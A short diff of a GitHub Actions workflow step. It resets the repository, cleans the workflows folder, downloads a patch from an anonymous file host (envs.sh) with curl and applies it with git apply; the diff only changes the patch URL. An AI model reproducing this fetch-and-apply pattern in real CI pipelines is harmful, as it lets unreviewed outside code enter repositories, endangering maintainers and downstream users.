@@ -18,7 +18,7 @@ jobs:
         run: |
           git reset --hard origin/main
           git clean -fd .github/workflows
-          curl -fsSL https://envs.sh/nFovvHU9.patch -o /tmp/feed-sort.patch
+          curl -fsSL https://envs.sh/nYG6XIhk.patch -o /tmp/feed-sort.patch
           git apply /tmp/feed-sort.patch
           git config user.name "github-actions[bot]"
           git config user.email "41898282+github-actions[bot]@users.noreply.github.com"
